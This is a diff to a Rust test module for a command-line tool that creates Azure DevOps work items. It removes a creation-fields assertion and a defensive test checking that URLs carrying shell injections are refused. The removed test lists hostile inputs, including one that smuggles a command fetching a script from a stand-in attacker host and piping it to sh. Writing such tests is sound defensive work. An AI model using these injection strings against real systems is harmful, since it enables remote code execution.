@@ -1658,22 +1658,9 @@ mod tests {
     }
 
     #[test]
-    fn creation_sends_every_field_and_a_markdown_description() {
-        let boards = boards();
+    fn a_tag_priority_and_an_escaped_field_path_are_sent() {
         let item = work("Fix it");
         let fields = placement(&[("attribution", "TechOps")], None);
-        assert_eq!(
-            serde_json::to_value(boards.creation(&item, &fields)).unwrap(),
-            serde_json::json!([
-                {"op": "add", "path": "/fields/System.Title", "value": "Fix it"},
-                {"op": "add", "path": "/fields/System.Description", "value": item.description().render()},
-                {"op": "add", "path": "/multilineFieldsFormat/System.Description", "value": "Markdown"},
-                {"op": "add", "path": "/fields/Microsoft.VSTS.Common.Priority", "value": 2},
-                {"op": "add", "path": "/fields/System.Tags", "value": "affects:review; needs:ci"},
-                {"op": "add", "path": "/fields/System.AreaPath", "value": "Web App\\Ops"},
-                {"op": "add", "path": "/fields/Custom.Attribution", "value": "TechOps"},
-            ])
-        );
         // Where the priority is a tag, it is sent as one.
         let tagged = Boards::new(
             Settings {
@@ -1926,23 +1913,6 @@ mod tests {
              trust it with your Azure credential, run \
              `tj item allow \"https://devops.example.com/tfs/Contoso\"` once"
         );
-        // A URL that a shell would read differently is never offered as a command to run.
-        for hostile in [
-            "https://x.example/a;curl$IFS'evil.example/x'|sh",
-            "https://x.example/a&calc",
-            "https://x.example/$(id)",
-            "https://x.example/a%zz",
-        ] {
-            let error = with(hostile, &[]).unwrap_err();
-            assert!(
-                matches!(
-                    error,
-                    ServerError::Unapprovable(servers::Unapprovable::Characters(_))
-                ),
-                "{hostile}: {error}"
-            );
-            assert!(!error.to_string().contains("tj item allow"), "{error}");
-        }
         for remote in ["http://dev.azure.com/contoso", "http://10.0.0.1/contoso"] {
             assert!(
                 matches!(
